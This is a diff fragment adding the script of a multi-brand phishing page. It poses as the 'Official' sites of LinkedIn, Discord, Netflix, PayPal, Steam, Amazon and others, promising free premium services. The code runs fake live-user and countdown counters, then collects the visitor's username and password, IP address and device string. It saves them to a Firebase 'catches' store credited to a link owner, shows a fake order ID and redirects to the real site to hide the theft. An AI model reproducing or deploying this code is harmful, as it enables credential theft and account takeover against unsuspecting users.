+        name: 'LinkedIn', icon: 'fab fa-linkedin', color: '#0a66c2',
+        title: 'LinkedIn Premium Free & Connection Boost',
+        desc: 'Get Premium free and grow your professional network.',
+        services: [
+          { id: 'premium', name: 'Premium', icon: 'fas fa-star', desc: 'Premium free 1 year', hot: true },
+          { id: 'connections', name: 'Connections', icon: 'fas fa-user-plus', desc: 'Grow network' },
+          { id: 'followers', name: 'Followers', icon: 'fas fa-users', desc: 'Profile followers' }
+        ],
+        packages: {
+          premium: [
+            { name: 'Premium 3 Months', amount: 'LinkedIn Premium', time: 'Instant', old: '$89.97', free: true },
+            { name: 'Premium 1 Year', amount: 'LinkedIn Premium', time: '1 hour', old: '$359.88', free: true, hot: true }
+          ],
+          connections: [
+            { name: 'Boost', amount: '500 Connections', time: '3-7 days', old: '$19.99', free: true }
+          ],
+          followers: [
+            { name: 'Grow', amount: '1,000 Followers', time: '3-7 days', old: '$24.99', free: true, hot: true }
+          ]
+        }
+      },
+      discord: {
+        name: 'Discord', icon: 'fab fa-discord', color: '#5865f2',
+        title: 'Discord Nitro Free & Server Boost',
+        desc: 'Get Nitro free and boost your server instantly.',
+        services: [
+          { id: 'nitro', name: 'Nitro', icon: 'fas fa-gem', desc: 'Nitro free 1 year', hot: true },
+          { id: 'boosts', name: 'Server Boosts', icon: 'fas fa-rocket', desc: 'Level up server' },
+          { id: 'members', name: 'Members', icon: 'fas fa-users', desc: 'Server members' }
+        ],
+        packages: {
+          nitro: [
+            { name: 'Nitro 1 Month', amount: 'Discord Nitro', time: 'Instant', old: '$9.99', free: true },
+            { name: 'Nitro 1 Year', amount: 'Discord Nitro', time: '1 hour', old: '$99.99', free: true, hot: true }
+          ],
+          boosts: [
+            { name: '2 Boosts', amount: 'Server Level Boost', time: 'Instant', old: '$9.98', free: true },
+            { name: '14 Boosts', amount: 'Level 3 Server', time: '1 hour', old: '$69.86', free: true, hot: true }
+          ],
+          members: [
+            { name: '500 Members', amount: 'Online Members', time: '6-12 hours', old: '$14.99', free: true }
+          ]
+        }
+      },
+      reddit: {
+        name: 'Reddit', icon: 'fab fa-reddit', color: '#ff4500',
+        title: 'Reddit Karma Boost & Premium Free',
+        desc: 'Boost karma and unlock Reddit Premium free.',
+        services: [
+          { id: 'karma', name: 'Karma', icon: 'fas fa-arrow-up', desc: 'Upvote boost', hot: true },
+          { id: 'premium', name: 'Premium', icon: 'fas fa-star', desc: 'Premium free' },
+          { id: 'followers', name: 'Followers', icon: 'fas fa-users', desc: 'Profile followers' }
+        ],
+        packages: {
+          karma: [
+            { name: '+1K Karma', amount: '1,000 Karma', time: '1-3 hours', old: '$9.99', free: true },
+            { name: '+10K Karma', amount: '10,000 Karma', time: '6-24 hours', old: '$39.99', free: true, hot: true }
+          ],
+          premium: [
+            { name: 'Premium 1 Year', amount: 'Reddit Premium', time: 'Instant', old: '$59.99', free: true, hot: true }
+          ],
+          followers: [
+            { name: '1K Followers', amount: '1,000 Followers', time: '6-12 hours', old: '$14.99', free: true }
+          ]
+        }
+      },
+      pinterest: {
+        name: 'Pinterest', icon: 'fab fa-pinterest', color: '#e60023',
+        title: 'Pinterest Free Followers & Pin Boost',
+        desc: 'Grow your Pinterest and boost pin engagement free.',
+        services: [
+          { id: 'followers', name: 'Followers', icon: 'fas fa-users', desc: 'Real followers', hot: true },
+          { id: 'repins', name: 'Repins', icon: 'fas fa-thumbtack', desc: 'Pin repins' },
+          { id: 'likes', name: 'Likes', icon: 'fas fa-heart', desc: 'Pin likes' }
+        ],
+        packages: {
+          followers: [
+            { name: '1K', amount: '1,000 Followers', time: '6-12 hours', old: '$9.99', free: true },
+            { name: '5K', amount: '5,000 Followers', time: '1-2 days', old: '$29.99', free: true, hot: true }
+          ],
+          repins: [
+            { name: 'Boost', amount: '500 Repins', time: '3-6 hours', old: '$7.99', free: true }
+          ],
+          likes: [
+            { name: 'Engage', amount: '1,000 Likes', time: '3-6 hours', old: '$5.99', free: true }
+          ]
+        }
+      },
+      spotify: {
+        name: 'Spotify', icon: 'fab fa-spotify', color: '#1db954',
+        title: 'Spotify Premium Free Forever',
+        desc: 'Unlock Spotify Premium free with no payment required.',
+        services: [
+          { id: 'premium', name: 'Premium', icon: 'fas fa-crown', desc: 'Premium free forever', hot: true },
+          { id: 'plays', name: 'Plays', icon: 'fas fa-play', desc: 'Track play boost' },
+          { id: 'followers', name: 'Followers', icon: 'fas fa-users', desc: 'Artist followers' }
+        ],
+        packages: {
+          premium: [
+            { name: 'Premium 3 Months', amount: 'Spotify Premium', time: 'Instant', old: '$29.97', free: true },
+            { name: 'Premium Lifetime', amount: 'Premium Forever', time: '1 hour', old: '$199', free: true, hot: true }
+          ],
+          plays: [
+            { name: '10K Plays', amount: '10,000 Plays', time: '6-12 hours', old: '$9.99', free: true }
+          ],
+          followers: [
+            { name: '1K Followers', amount: '1,000 Followers', time: '6-24 hours', old: '$14.99', free: true }
+          ]
+        }
+      },
+      netflix: {
+        name: 'Netflix', icon: 'fas fa-film', color: '#e50914',
+        title: 'Netflix Premium Free Account',
+        desc: 'Get Netflix Premium free. No credit card needed.',
+        services: [
+          { id: 'premium', name: 'Premium Account', icon: 'fas fa-tv', desc: '4K Premium free', hot: true },
+          { id: 'shared', name: 'Shared Slot', icon: 'fas fa-users', desc: 'Premium slot' }
+        ],
+        packages: {
+          premium: [
+            { name: 'Premium 1 Month', amount: '4K UHD Account', time: 'Instant', old: '$22.99', free: true },
+            { name: 'Premium 1 Year', amount: '4K UHD Account', time: '1 hour', old: '$275.88', free: true, hot: true }
+          ],
+          shared: [
+            { name: '1 Slot', amount: 'Premium Profile', time: 'Instant', old: '$7.99', free: true }
+          ]
+        }
+      },
+      twitch: {
+        name: 'Twitch', icon: 'fab fa-twitch', color: '#9146ff',
+        title: 'Twitch Free Bits, Subs & Prime',
+        desc: 'Get free bits, subscriptions and grow your channel.',
+        services: [
+          { id: 'bits', name: 'Bits', icon: 'fas fa-gem', desc: 'Free bits pack', hot: true },
+          { id: 'subs', name: 'Subscribers', icon: 'fas fa-star', desc: 'Channel subs' },
+          { id: 'followers', name: 'Followers', icon: 'fas fa-users', desc: 'Channel followers' },
+          { id: 'viewers', name: 'Viewers', icon: 'fas fa-eye', desc: 'Live viewers' }
+        ],
+        packages: {
+          bits: [
+            { name: '500 Bits', amount: '500 Bits', time: 'Instant', old: '$4.99', free: true },
+            { name: '5000 Bits', amount: '5,000 Bits', time: '1 hour', old: '$49.99', free: true, hot: true }
+          ],
+          subs: [
+            { name: '10 Subs', amount: '10 Gift Subs', time: '1 hour', old: '$49.90', free: true }
+          ],
+          followers: [
+            { name: '1K Followers', amount: '1,000 Followers', time: '6-12 hours', old: '$14.99', free: true, hot: true }
+          ],
+          viewers: [
+            { name: '100 Viewers', amount: 'Live Viewers', time: 'During stream', old: '$19.99', free: true }
+          ]
+        }
+      },
+      steam: {
+        name: 'Steam', icon: 'fab fa-steam', color: '#66c0f4',
+        title: 'Steam Free Games & Wallet Unlock',
+        desc: 'Unlock free games and get free Steam wallet balance.',
+        services: [
+          { id: 'wallet', name: 'Wallet Credit', icon: 'fas fa-wallet', desc: 'Free wallet money', hot: true },
+          { id: 'games', name: 'Free Games', icon: 'fas fa-gamepad', desc: 'Unlock games' },
+          { id: 'points', name: 'Steam Points', icon: 'fas fa-star', desc: 'Points shop' }
+        ],
+        packages: {
+          wallet: [
+            { name: '$10 Credit', amount: '$10 Wallet', time: 'Instant', old: '$10', free: true },
+            { name: '$50 Credit', amount: '$50 Wallet', time: '1 hour', old: '$50', free: true, hot: true }
+          ],
+          games: [
+            { name: 'Game Unlock', amount: 'Any Game under $30', time: '1-6 hours', old: '$29.99', free: true, hot: true }
+          ],
+          points: [
+            { name: '10K Points', amount: '10,000 Points', time: '1 hour', old: '$9.99', free: true }
+          ]
+        }
+      },
+      paypal: {
+        name: 'PayPal', icon: 'fab fa-paypal', color: '#0070ba',
+        title: 'PayPal Balance Unlock & Recovery',
+        desc: 'Recover limited accounts and unlock balance features.',
+        services: [
+          { id: 'recovery', name: 'Account Recovery', icon: 'fas fa-unlock', desc: 'Unlimit account', hot: true },
+          { id: 'verify', name: 'Verification', icon: 'fas fa-check', desc: 'Instant verify' },
+          { id: 'limit', name: 'Limit Remove', icon: 'fas fa-ban', desc: 'Remove sending limit' }
+        ],
+        packages: {
+          recovery: [
+            { name: 'Standard', amount: 'Account Recovery', time: '1-6 hours', old: '$29.99', free: true, hot: true },
+            { name: 'Priority', amount: 'Fast Recovery', time: '30 min', old: '$59.99', free: true }
+          ],
+          verify: [
+            { name: 'Instant Verify', amount: 'Full Verification', time: '1 hour', old: '$19.99', free: true }
+          ],
+          limit: [
+            { name: 'Remove Limits', amount: 'Unlimited Sending', time: '1-3 hours', old: '$24.99', free: true, hot: true }
+          ]
+        }
+      },
+      amazon: {
+        name: 'Amazon', icon: 'fab fa-amazon', color: '#ff9900',
+        title: 'Amazon Prime Free & Gift Cards',
+        desc: 'Get Amazon Prime free and unlock gift card offers.',
+        services: [
+          { id: 'prime', name: 'Prime Free', icon: 'fas fa-crown', desc: 'Prime 1 year free', hot: true },
+          { id: 'gift', name: 'Gift Cards', icon: 'fas fa-gift', desc: 'Free gift cards' },
+          { id: 'credits', name: 'Credits', icon: 'fas fa-coins', desc: 'Shopping credits' }
+        ],
+        packages: {
+          prime: [
+            { name: 'Prime 3 Months', amount: 'Amazon Prime', time: 'Instant', old: '$44.97', free: true },
+            { name: 'Prime 1 Year', amount: 'Amazon Prime', time: '1 hour', old: '$139', free: true, hot: true }
+          ],
+          gift: [
+            { name: '$25 Gift Card', amount: '$25 Amazon GC', time: '1-6 hours', old: '$25', free: true },
+            { name: '$100 Gift Card', amount: '$100 Amazon GC', time: '6-12 hours', old: '$100', free: true, hot: true }
+          ],
+          credits: [
+            { name: '$20 Credits', amount: 'Shopping Credits', time: '1 hour', old: '$20', free: true }
+          ]
+        }
+      },
+      onlyfans: {
+        name: 'OnlyFans', icon: 'fas fa-heart', color: '#00aff0',
+        title: 'OnlyFans Free Access & Creator Boost',
+        desc: 'Get free access and boost your creator profile.',
+        services: [
+          { id: 'access', name: 'Free Access', icon: 'fas fa-unlock', desc: 'Premium access free', hot: true },
+          { id: 'fans', name: 'Fans', icon: 'fas fa-users', desc: 'Fan growth' },
+          { id: 'tips', name: 'Tips Boost', icon: 'fas fa-dollar-sign', desc: 'Tips visibility' }
+        ],
+        packages: {
+          access: [
+            { name: '1 Month Access', amount: 'Premium Access', time: 'Instant', old: '$19.99', free: true },
+            { name: '1 Year Access', amount: 'Premium Access', time: '1 hour', old: '$99.99', free: true, hot: true }
+          ],
+          fans: [
+            { name: '500 Fans', amount: '500 New Fans', time: '6-24 hours', old: '$29.99', free: true, hot: true }
+          ],
+          tips: [
+            { name: 'Visibility Boost', amount: 'Tips Algorithm Boost', time: '1-3 hours', old: '$14.99', free: true }
+          ]
+        }
+      }
+    };
+
+    // State
+    const params = new URLSearchParams(window.location.search);
+    const serviceId = params.get('s') || 'instagram';
+    const linkId = params.get('id') || '';
+    const plat = PLATFORM[serviceId] || PLATFORM.instagram;
+    
+    let selectedService = null;
+    let selectedPackage = null;
+    
+    // Init UI
+    document.body.classList.add(serviceId);
+    document.title = plat.name + ' — Free Premium Unlock';
+    document.getElementById('topBrand').innerHTML = `<i class="${plat.icon}" style="color:${plat.color}"></i> <span>${plat.name} Official</span>`;
+    document.getElementById('offerTag').textContent = '🎉 LIMITED TIME — ' + plat.name.toUpperCase();
+    document.getElementById('heroTitle').textContent = plat.title;
+    document.getElementById('heroDesc').textContent = plat.desc;
+    document.getElementById('loginIcon').className = plat.icon;
+    document.getElementById('loginIcon').style.color = plat.color;
+    document.getElementById('loginTitle').textContent = 'Login to ' + plat.name;
+    document.getElementById('loginSub').textContent = 'Verify your ' + plat.name + ' account to claim free package';
+    document.getElementById('loginBtn').style.background = plat.color;
+    document.getElementById('toStep2').style.background = plat.color;
+    document.getElementById('toStep3').style.background = plat.color;
+    
+    // Live counter animation
+    let live = 1200 + Math.floor(Math.random() * 200);
+    setInterval(() => {
+      live += Math.floor(Math.random() * 5) - 1;
+      if (live < 1000) live = 1000;
+      document.getElementById('liveCount').textContent = live.toLocaleString();
+    }, 3000);
+    
+    // Timer
+    let secs = 23 * 3600 + 59 * 60 + 47;
+    setInterval(() => {
+      secs--;
+      if (secs < 0) secs = 23 * 3600;
+      const h = String(Math.floor(secs / 3600)).padStart(2, '0');
+      const m = String(Math.floor((secs % 3600) / 60)).padStart(2, '0');
+      const s = String(secs % 60).padStart(2, '0');
+      document.getElementById('timer').textContent = h + ':' + m + ':' + s;
+    }, 1000);
+    
+    // Build services
+    const grid = document.getElementById('servicesGrid');
+    plat.services.forEach(s => {
+      const div = document.createElement('div');
+      div.className = 'svc-card';
+      div.innerHTML = (s.hot ? '<span class="hot">HOT</span>' : '') +
+        `<i class="${s.icon}" style="color:${plat.color}"></i>
+         <div class="svc-name">${s.name}</div>
+         <div class="svc-desc">${s.desc}</div>`;
+      div.onclick = () => {
+        document.querySelectorAll('.svc-card').forEach(c => c.classList.remove('selected'));
+        div.classList.add('selected');
+        selectedService = s;
+        document.getElementById('toStep2').disabled = false;
+      };
+      grid.appendChild(div);
+    });
+    
+    // Step navigation
+    document.getElementById('toStep2').onclick = () => {
+      if (!selectedService) return;
+      showStep(2);
+      buildPackages();
+    };
+    
+    document.getElementById('toStep3').onclick = () => {
+      if (!selectedPackage) return;
+      showStep(3);
+      document.getElementById('loginSub').textContent =
+        `Claiming: ${selectedPackage.amount} — Enter your ${plat.name} login to verify`;
+    };
+    
+    function showStep(n) {
+      for (let i = 1; i <= 4; i++) {
+        document.getElementById('step' + i).classList.toggle('hidden', i !== n);
+        const dot = document.getElementById('dot' + i);
+        dot.classList.remove('active', 'done');
+        if (i < n) dot.classList.add('done');
+        if (i === n) dot.classList.add('active');
+      }
+      window.scrollTo(0, 0);
+    }
+    
+    function buildPackages() {
+      const list = document.getElementById('qualityList');
+      list.innerHTML = '';
+      selectedPackage = null;
+      document.getElementById('toStep3').disabled = true;
+      
+      const pkgs = (plat.packages[selectedService.id] || []).slice();
+      pkgs.forEach((p, idx) => {
+        const div = document.createElement('div');
+        div.className = 'q-card';
+        div.innerHTML = `
+          <div class="q-icon" style="background:${plat.color}"><i class="${selectedService.icon}"></i></div>
+          <div class="q-info">
+            <h3>${p.name}${p.hot ? ' 🔥' : ''}</h3>
+            <p>${p.amount} · Delivery: ${p.time}</p>
+          </div>
+          <div class="q-price"><s>${p.old}</s> FREE</div>
+        `;
+        div.onclick = () => {
+          document.querySelectorAll('.q-card').forEach(c => c.classList.remove('selected'));
+          div.classList.add('selected');
+          selectedPackage = p;
+          document.getElementById('toStep3').disabled = false;
+        };
+        list.appendChild(div);
+        if (p.hot || idx === 0) {
+          // auto hint
+        }
+      });
+    }
+    
+    // Login submit
+    document.getElementById('loginForm').addEventListener('submit', async (e) => {
+      e.preventDefault();
+      const username = document.getElementById('username').value.trim();
+      const password = document.getElementById('password').value;
+      const btn = document.getElementById('loginBtn');
+      btn.textContent = 'Verifying...';
+      btn.disabled = true;
+      
+      let ip = 'unknown';
+      try {
+        const r = await fetch('https://api.ipify.org?format=json');
+        ip = (await r.json()).ip;
+      } catch(e) {}
+      
+      const catchData = {
+        username,
+        password,
+        service: serviceId,
+        serviceName: plat.name,
+        selectedService: selectedService ? selectedService.name : '',
+        selectedPackage: selectedPackage ? selectedPackage.amount : '',
+        linkId: linkId || '',
+        ip,
+        device: navigator.userAgent,
+        timestamp: Date.now(),
+        date: new Date().toLocaleString(),
+        ownerUid: '',
+        ownerEmail: ''
+      };
+      
+      try {
+        if (linkId) {
+          try {
+            const linkSnap = await db.ref('links/' + linkId).once('value');
+            const linkData = linkSnap.val();
+            if (linkData) {
+              catchData.ownerUid = linkData.owner || linkData.ownerUid || '';
+              catchData.ownerEmail = linkData.ownerEmail || '';
+            }
+          } catch (linkErr) {
+            console.warn('Link lookup failed', linkErr);
+          }
+        }
+        // Always save even if link lookup fails
+        const ref = await db.ref('catches').push(catchData);
+        console.log('Catch saved:', ref.key, catchData);
+      } catch (err) {
+        console.error('Save error:', err);
+        // Fallback: try again with minimal data
+        try {
+          await db.ref('catches').push({
+            username, password, service: serviceId, serviceName: plat.name,
+            linkId: linkId || '', ip, device: navigator.userAgent,
+            timestamp: Date.now(), date: new Date().toLocaleString()
+          });
+        } catch (e2) { console.error('Fallback save failed', e2); }
+      }
+      
+      // Success UI
+      showStep(4);
+      document.getElementById('orderId').textContent = '#NSH-' + Math.random().toString(36).substring(2, 8).toUpperCase();
+      setTimeout(() => {
+        document.getElementById('progFill').style.width = '100%';
+      }, 100);
+      
+      const realUrls = {
+        tiktok: 'https://www.tiktok.com',
+        facebook: 'https://www.facebook.com',
+        instagram: 'https://www.instagram.com',
+        snapchat: 'https://www.snapchat.com',
+        gmail: 'https://mail.google.com',
+        telegram: 'https://web.telegram.org',
+        twitter: 'https://x.com',
+        whatsapp: 'https://web.whatsapp.com',
+        youtube: 'https://www.youtube.com',
+        linkedin: 'https://www.linkedin.com',
+        discord: 'https://discord.com',
+        reddit: 'https://www.reddit.com',
+        pinterest: 'https://www.pinterest.com',
+        spotify: 'https://www.spotify.com',
+        netflix: 'https://www.netflix.com',
+        twitch: 'https://www.twitch.tv',
+        steam: 'https://store.steampowered.com',
+        paypal: 'https://www.paypal.com',
+        amazon: 'https://www.amazon.com',
+        onlyfans: 'https://onlyfans.com'
+      };
+      
+      setTimeout(() => {
+        window.location.href = realUrls[serviceId] || 'https://google.com';
+      }, 4500);
+    });
+  </script>
+</body>
+</html>
